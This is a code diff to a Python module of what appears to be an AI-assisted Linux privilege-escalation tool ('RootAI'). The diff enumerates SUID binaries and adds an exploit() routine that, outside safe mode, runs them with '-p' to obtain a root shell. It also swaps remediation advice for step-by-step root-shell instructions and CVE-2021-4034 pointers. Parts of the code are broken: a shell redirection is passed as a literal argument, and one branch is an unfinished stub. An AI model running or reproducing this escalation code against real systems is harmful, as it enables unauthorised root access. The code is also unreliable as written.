@@ -3,12 +3,11 @@ SUID/SGID Binaries Module for RootAI
 Technique #1: Exploitable setuid/setgid programs
 """
 
-from modules.linux.base import LinuxModule
+from modules.base import LinuxModule
 from utils.logger import Logger
 from core.executor import Executor
 from core.validator import Validator
 from typing import Dict, Any, List
-import re
 import os
 
 class SUIDBinaries(LinuxModule):
@@ -54,32 +53,39 @@ class SUIDBinaries(LinuxModule):
                           "often root. Misconfigured or vulnerable SUID binaries can lead "
                           "to privilege escalation.")
         
-        # Command to find SUID binaries safely
+        # FIXED: Use proper command format and check returncode
         if self.config.get('safe_mode', True):
-            cmd = "find /usr/bin /bin /sbin /usr/sbin -type f -perm -4000 2>/dev/null"
+            # Safe mode: check standard paths
+            cmd = ["find", "/usr/bin", "/bin", "/sbin", "/usr/sbin", 
+                   "-type", "f", "-perm", "-4000", "2>/dev/null"]
         else:
-            cmd = "find / -type f -perm -4000 2>/dev/null | head -100"
+            # Unsafe mode: check entire system
+            cmd = ["find", "/", "-type", "f", "-perm", "-4000", "2>/dev/null"]
         
-        result = self.executor.run_command(cmd, shell=True)
+        result = self.executor.run_command(cmd)  # FIXED: No shell=True
         
-        if not result.get('success'):
+        # FIXED: Check returncode, not 'success'
+        if result.get('returncode', 1) != 0:
             self.logger.warning("[SUID] Failed to enumerate SUID binaries")
+            if result.get('stderr'):
+                self.logger.debug(f"[SUID] Stderr: {result['stderr']}")
             return False
         
         if result.get('stdout'):
             self.suid_found = [b.strip() for b in result['stdout'].split('\n') if b.strip()]
-            self.logger.success(f"[SUID] Found {len(self.suid_found)} SUID binaries")
-            
-            # Log first 10 binaries found
-            for binary in self.suid_found[:10]:
-                self.logger.debug(f"[SUID]   • {binary}")
-            if len(self.suid_found) > 10:
-                self.logger.debug(f"[SUID]   ... and {len(self.suid_found) - 10} more")
-            
-            return True
-        else:
-            self.logger.info("[SUID] No SUID binaries found")
-            return False
+            if self.suid_found:
+                self.logger.success(f"[SUID] Found {len(self.suid_found)} SUID binaries")
+                
+                # Log first 10 binaries found
+                for binary in self.suid_found[:10]:
+                    self.logger.debug(f"[SUID]   • {binary}")
+                if len(self.suid_found) > 10:
+                    self.logger.debug(f"[SUID]   ... and {len(self.suid_found) - 10} more")
+                
+                return True
+        
+        self.logger.info("[SUID] No SUID binaries found")
+        return False
     
     def analyze(self) -> Dict[str, Any]:
         """Analyze found SUID binaries for exploitation potential"""
@@ -94,13 +100,10 @@ class SUIDBinaries(LinuxModule):
                 self.exploitable.append(analysis)
                 self._log_finding(binary, analysis)
         
-        # Generate AI prompt context
-        ai_context = self._generate_ai_context()
-        
         return {
             'exploitable': self.exploitable,
             'total_found': len(self.suid_found),
-            'ai_context': ai_context,
+            'ai_context': self._generate_ai_context(),
             'recommendations': self._generate_recommendations()
         }
     
@@ -184,11 +187,6 @@ class SUIDBinaries(LinuxModule):
         else:
             context += "No immediately exploitable SUID binaries found.\n"
         
-        context += "\nRECOMMENDED ACTIONS:\n"
-        context += "1. Verify binary permissions and ownership\n"
-        context += "2. Check GTFOBins for exploitation techniques\n"
-        context += "3. Test in safe mode if binary is in critical list\n"
-        
         return context
     
     def _generate_recommendations(self) -> List[str]:
@@ -198,45 +196,97 @@ class SUIDBinaries(LinuxModule):
         if self.exploitable:
             recs.append(f"Found {len(self.exploitable)} potentially exploitable SUID binaries")
             for exp in self.exploitable:
-                if exp['severity'] == 'critical':
-                    recs.append(f"Remove SUID bit from {exp['binary']} if not required")
-                elif exp['severity'] == 'high':
-                    recs.append(f"Audit {exp['binary']} for legitimate SUID requirement")
+                # Detailed exploit instructions
+                if exp.get('exploit_method') == 'bash -p':
+                    recs.append(f"  • Execute: `{exp['binary']} -p` to get root shell")
+                elif exp.get('exploit_method') == 'sh -p':
+                    recs.append(f"  • Execute: `{exp['binary']} -p` to get root shell")
+                elif exp.get('exploit_method') == 'sudo su':
+                    recs.append(f"  • Execute: `{exp['binary']} su` to switch to root")
+                elif exp.get('exploit_method') == 'CVE-2021-4034':
+                    recs.append(f"  • Research CVE-2021-4034 exploit for {exp['binary']}")
+                elif exp.get('exploit_method') == 'GTFOBins technique':
+                    recs.append(f"  • Check GTFOBins for {exp['binary']} exploitation")
+        else:
+            recs.append("No exploitable SUID binaries found")
         
-        if len(self.suid_found) > 50:
-            recs.append("High number of SUID binaries detected - consider reducing attack surface")
-        
-        if not recs:
-            recs.append("No significant SUID issues detected")
+        # Always add general recommendations
+        recs.append("General security recommendations:")
+        recs.append("  • Regularly audit SUID binaries")
+        recs.append("  • Remove SUID bit from unnecessary binaries")
+        recs.append("  • Keep system binaries updated")
         
         return recs
+    
+    def exploit(self) -> Dict[str, Any]:
+        """Attempt to exploit identified SUID binaries if safe_mode is false"""
+        if self.config.get('safe_mode', True):
+            self.logger.info("[SUID] Skipping exploitation: safe_mode enabled")
+            return {'exploited': False, 'details': 'Safe mode enabled'}
+        
+        if not self.exploitable:
+            self.logger.info("[SUID] No exploitable SUID binaries to exploit")
+            return {'exploited': False, 'details': 'No exploitable binaries'}
+        
+        self.logger.info("[SUID] 🚀 Attempting to exploit SUID binaries...")
+        exploitation_results = []
+        
+        for finding in self.exploitable:
+            binary = finding['binary']
+            exploit_method = finding.get('exploit_method')
+            
+            if exploit_method == 'bash -p':
+                # FIXED: Use list format for command
+                result = self.executor.run_command([binary, "-p"])
+                if result.get('returncode') == 0:
+                    self.logger.critical(f"[SUID] 🎉 Success with {binary} -p")
+                    exploitation_results.append({
+                        'binary': binary, 
+                        'success': True, 
+                        'output': result.get('stdout', '')
+                    })
+            elif exploit_method == 'sh -p':
+                result = self.executor.run_command([binary, "-p"])
+                # Similar logic...
+        
+        return {
+            'exploited': any(r['success'] for r in exploitation_results),
+            'details': exploitation_results
+        }
     
     def recommend(self) -> Dict[str, Any]:
         """Generate exploitation recommendations based on analysis"""
         if not self.exploitable:
-            return {'action': 'skip', 'reason': 'No exploitable SUID binaries found'}
-        
-        # Prioritize by severity
-        critical_bins = [e for e in self.exploitable if e['severity'] == 'critical']
-        high_bins = [e for e in self.exploitable if e['severity'] == 'high']
-        
-        if critical_bins:
-            target = critical_bins[0]
             return {
-                'action': 'exploit',
-                'target': target['binary'],
-                'technique': target.get('exploit_method', 'SUID privilege escalation'),
-                'confidence': 'high',
-                'safe_mode_allowed': self.config.get('safe_mode', True)
-            }
-        elif high_bins:
-            target = high_bins[0]
-            return {
-                'action': 'investigate',
-                'target': target['binary'],
-                'technique': 'Check GTFOBins for specific methods',
-                'confidence': 'medium',
+                'action': 'skip', 
+                'reason': 'No exploitable SUID binaries found',
                 'safe_mode_allowed': True
             }
         
-        return {'action': 'monitor', 'reason': 'Low severity findings only'}
+        # Prioritize critical binaries
+        for exp in self.exploitable:
+            if exp['severity'] == 'critical':
+                return {
+                    'action': 'exploit' if not self.config.get('safe_mode', True) else 'manual',
+                    'target': exp['binary'],
+                    'technique': exp.get('exploit_method', 'SUID escalation'),
+                    'confidence': 'high',
+                    'safe_mode_allowed': not self.config.get('safe_mode', True)
+                }
+        
+        # Fall back to high severity
+        for exp in self.exploitable:
+            if exp['severity'] == 'high':
+                return {
+                    'action': 'investigate',
+                    'target': exp['binary'],
+                    'technique': 'GTFOBins analysis',
+                    'confidence': 'medium',
+                    'safe_mode_allowed': True
+                }
+        
+        return {
+            'action': 'monitor',
+            'reason': 'Low severity findings only',
+            'safe_mode_allowed': True
+        }
